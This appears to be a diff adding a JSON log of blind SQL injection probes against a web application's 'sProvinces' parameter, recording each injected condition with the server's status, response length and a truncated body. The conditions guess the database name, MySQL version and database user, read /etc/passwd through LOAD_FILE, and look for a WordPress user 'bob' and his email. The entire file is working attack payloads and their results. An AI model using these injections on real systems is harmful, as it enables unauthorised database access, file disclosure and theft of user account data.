@@ -1,0 +1,77 @@
+{
+ "slice": "M",
+ "res": {
+  "db_seeds": {
+   "cond": "(SELECT database())='seeds",
+   "s": 200,
+   "len": 23608,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT database())='seeds\",\"raOut\":[{\"SRC__key\":398,\"SRC_na"
+  },
+  "db_s": {
+   "cond": "(SELECT database()) LIKE 's%",
+   "s": 200,
+   "len": 97150,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT database()) LIKE 's%\",\"raOut\":[{\"SRC__key\":214,\"SRC_"
+  },
+  "db_seeds1": {
+   "cond": "(SELECT database())='seeds1",
+   "s": 200,
+   "len": 23609,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT database())='seeds1\",\"raOut\":[{\"SRC__key\":398,\"SRC_n"
+  },
+  "db_seeds_1": {
+   "cond": "(SELECT database())='seeds_1",
+   "s": 200,
+   "len": 97150,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT database())='seeds_1\",\"raOut\":[{\"SRC__key\":214,\"SRC_"
+  },
+  "ver8": {
+   "cond": "(SELECT @@version) LIKE '8%",
+   "s": 200,
+   "len": 23609,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT @@version) LIKE '8%\",\"raOut\":[{\"SRC__key\":398,\"SRC_n"
+  },
+  "ver5": {
+   "cond": "(SELECT @@version) LIKE '5%",
+   "s": 200,
+   "len": 23609,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT @@version) LIKE '5%\",\"raOut\":[{\"SRC__key\":398,\"SRC_n"
+  },
+  "userseed": {
+   "cond": "(SELECT user()) LIKE 'seed%",
+   "s": 200,
+   "len": 97149,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT user()) LIKE 'seed%\",\"raOut\":[{\"SRC__key\":214,\"SRC_n"
+  },
+  "filepriv": {
+   "cond": "(SELECT LOAD_FILE('/etc/passwd')) LIKE '%root%",
+   "s": 200,
+   "len": 23630,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT LOAD_FILE('\\/etc\\/passwd')) LIKE '%root%\",\"raOut\":[{"
+  },
+  "wpusers": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_name='wp_users')>0",
+   "s": 200,
+   "len": 164,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table"
+  },
+  "wpuser_bob": {
+   "cond": "(SELECT user_login FROM seeds.wp_users WHERE ID=1)='bob",
+   "s": 200,
+   "len": 141,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT user_login FROM seeds.wp_users WHERE ID=1)='bob\",\"r"
+  },
+  "wpemail": {
+   "cond": "(SELECT user_email FROM seeds.wp_users WHERE ID=1) LIKE 'bob%",
+   "s": 200,
+   "len": 147,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT user_email FROM seeds.wp_users WHERE ID=1) LIKE 'bo"
+  },
+  "ntab": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())>50",
+   "s": 200,
+   "len": 167,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table"
+  }
+ }
+}
